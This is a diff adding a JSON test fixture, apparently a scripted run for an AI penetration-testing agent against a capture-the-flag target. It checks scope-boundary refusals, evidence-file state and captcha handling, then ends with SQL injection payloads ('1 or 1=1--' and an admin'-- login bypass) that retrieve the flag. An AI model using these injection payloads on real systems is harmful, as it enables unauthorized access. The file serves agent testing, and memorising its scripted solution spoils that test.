@@ -1,0 +1,93 @@
+[
+{
+"note": "开局探针（e2e 自检要它）",
+"tool": "entry_probe",
+"args": {
+"url": "{target}"
+}
+},
+{
+"note": "① 拒绝：撞自家越界闸",
+"tool": "http_request",
+"args": {
+"method": "GET",
+"url": "http://10.255.255.1/"
+}
+},
+{
+"note": "① 拒绝：再撞一发",
+"tool": "http_request",
+"args": {
+"method": "GET",
+"url": "http://10.255.255.2/admin"
+}
+},
+{
+"note": "② 状态：写证据并读一次",
+"tool": "write_file",
+"args": {
+"path": "evidence/a.txt",
+"content": "flag 候选：先记下来\n"
+}
+},
+{
+"tool": "read_file",
+"args": {
+"path": "evidence/a.txt"
+}
+},
+{
+"note": "② 状态：模拟重建（删掉）",
+"tool": "run_cmd",
+"args": {
+"command": "rm -f evidence/a.txt; ls evidence || true"
+}
+},
+{
+"tool": "read_file",
+"args": {
+"path": "evidence/a.txt"
+}
+},
+{
+"note": "③ 图形码：撞一张",
+"tool": "http_request",
+"args": {
+"method": "GET",
+"url": "{target}/captcha"
+}
+},
+{
+"note": "③ 图形码：照做",
+"tool": "run_cmd",
+"args": {
+"command": "python3 tools/captcha.py --help || true"
+}
+},
+{
+"note": "④ lead/重活：一次重活调用",
+"tool": "payload_probe",
+"args": {
+"url": "{target}/login",
+"param": "q",
+"payloads": [
+"1 or 1=1--"
+]
+}
+},
+{
+"note": "拿旗",
+"tool": "http_request",
+"args": {
+"method": "GET",
+"url": "{target}/login?username=admin'--+-&password=x"
+}
+},
+{
+"tool": "report_flag",
+"args": {
+"flag": "{flag}",
+"evidence": "登录口 SQL 注入后响应体里的 flag"
+}
+}
+]
